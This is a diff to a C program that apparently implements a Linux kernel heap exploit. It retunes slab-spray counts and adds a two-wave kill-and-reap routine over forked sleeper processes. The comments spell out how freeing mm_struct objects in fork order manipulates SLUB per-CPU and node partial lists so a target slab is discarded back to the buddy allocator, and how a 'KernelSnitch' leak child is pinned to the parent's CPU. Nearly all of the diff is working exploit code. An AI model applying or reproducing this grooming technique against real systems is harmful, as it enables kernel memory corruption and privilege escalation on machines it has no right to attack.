@@ -44,8 +44,8 @@
 #define RC_MAX_PIDS     4096
 #define RC_MAX_SOCKS    512
 
-static int g_pre_slabs = 8;
-static int g_post_slabs = 4;
+static int g_pre_slabs = 16;
+static int g_post_slabs = 3;
 static int g_burst_socks = 256;
 static int g_spray_socks = 64;
 static int g_do_probe = 0;
@@ -73,6 +73,18 @@ static pid_t fork_sleeper(void) {
     return p;
 }
 
+/* Sequential kill+reap in fork order: children in the same mm slab are
+ * consecutive fork indices, so this frees slabs one at a time (first free
+ * freezes the slab onto this CPU's cpu_partial list; a drain at pobjects>13
+ * moves S's slab to the node partial list while it still has inuse objects). */
+static void kill_reap_seq(pid_t *ps, int n) {
+    for (int i = 0; i < n; i++) {
+        if (ps[i] <= 0) continue;
+        kill(ps[i], SIGKILL);
+        waitpid(ps[i], NULL, 0);
+        ps[i] = -1;
+    }
+}
 static void kill_reap_all(pid_t *ps, int n) {
     for (int i = 0; i < n; i++)
         if (ps[i] > 0) kill(ps[i], SIGKILL);
@@ -111,8 +123,8 @@ int main(int argc, char **argv) {
     }
     if (g_burst_socks < 0 || g_burst_socks > RC_MAX_SOCKS) g_burst_socks = 256;
     if (g_spray_socks < 0 || g_spray_socks > RC_MAX_SOCKS) g_spray_socks = 64;
-    if (g_pre_slabs < 1) g_pre_slabs = 8;
-    if (g_post_slabs < 1) g_post_slabs = 4;
+    if (g_pre_slabs < 1) g_pre_slabs = 16;
+    if (g_post_slabs < 1) g_post_slabs = 3;
 
     struct rlimit rl;
     if (getrlimit(RLIMIT_NOFILE, &rl) == 0) {
@@ -146,7 +158,13 @@ int main(int argc, char **argv) {
 
     /* ---- 2. leak child: its own mm is what KernelSnitch leaks --------- */
     pid_t leak = fork();
-    if (leak == 0) { ks_worker(o); _exit(0); }
+    if (leak == 0) {
+        ks_worker(o);
+        /* Free the mm on the parent's CPU so its slab freezes onto the same
+           per-CPU cpu_partial list as all sleeper frees. */
+        pin_cpu(g_parent_cpu);
+        _exit(0);
+    }
     if (leak <= 0) { printf("[rc] fork leak failed\n"); kill_reap_all(pids, npids); return 1; }
 
     /* ---- 3. post sleepers: fill the leak child's slab ----------------- */
@@ -207,11 +225,24 @@ int main(int argc, char **argv) {
            g_burst_socks, g_spray_socks, (unsigned long long)(now_ms() - t0));
     fflush(stdout);
 
-    /* ---- 6. free all sleeper mm_structs (empty slabs -> buddy head) --- */
+    /* ---- 6. free sleeper mm_structs in two waves -----------------------
+     * Wave 1 (pre children, fork order): each full slab freezes onto the CPU3
+     * cpu_partial list; once pobjects > 13 the list is drained and S's slab
+     * (frozen first by the leak child's exit, still holding post children)
+     * moves to the node partial list unfrozen.
+     * Wave 2 (post children): frees S's remaining objects; the last free on
+     * the node-partial slab sees nr_partial >= min_partial -> discard_slab
+     * -> S returns to buddy (LIFO head). */
     uint64_t tfree = now_ms();
-    kill_reap_all(pids, npids);
-    printf("[rc] all sleepers reaped t=%llums (kill+reap %llums)\n",
+    int pre_n_actual = post_start;
+    kill_reap_seq(pids, pre_n_actual);
+    printf("[rc] wave1 (pre) reaped %d t=%llums (%llums)\n", pre_n_actual,
            (unsigned long long)(now_ms() - t0),
+           (unsigned long long)(now_ms() - tfree));
+    fflush(stdout);
+    kill_reap_seq(pids + pre_n_actual, npids - pre_n_actual);
+    printf("[rc] wave2 (post) reaped %d t=%llums (kill+reap %llums)\n",
+           npids - pre_n_actual, (unsigned long long)(now_ms() - t0),
            (unsigned long long)(now_ms() - tfree));
     fflush(stdout);
 
@@ -245,7 +276,7 @@ int main(int argc, char **argv) {
         if (po != MAP_FAILED) {
             memset(po, 0, 4096);
             pid_t pr = fork();
-            if (pr == 0) { ks_worker(po); _exit(0); }
+            if (pr == 0) { ks_worker(po); pin_cpu(g_parent_cpu); _exit(0); }
             int gw = 0;
             while (!po->done && gw++ < 180000) usleep(1000);
             waitpid(pr, NULL, 0);
